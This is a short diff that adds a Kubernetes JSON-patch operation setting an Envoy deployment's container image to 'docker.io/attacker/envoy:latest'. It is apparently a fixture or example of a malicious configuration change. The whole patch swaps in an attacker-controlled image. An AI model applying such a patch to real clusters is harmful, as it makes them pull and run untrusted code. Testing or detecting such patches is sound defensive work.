@@ -1,0 +1,5 @@
+- op: add
+  path: /spec/provider/kubernetes/envoyDeployment
+  value:
+    container:
+      image: docker.io/attacker/envoy:latest
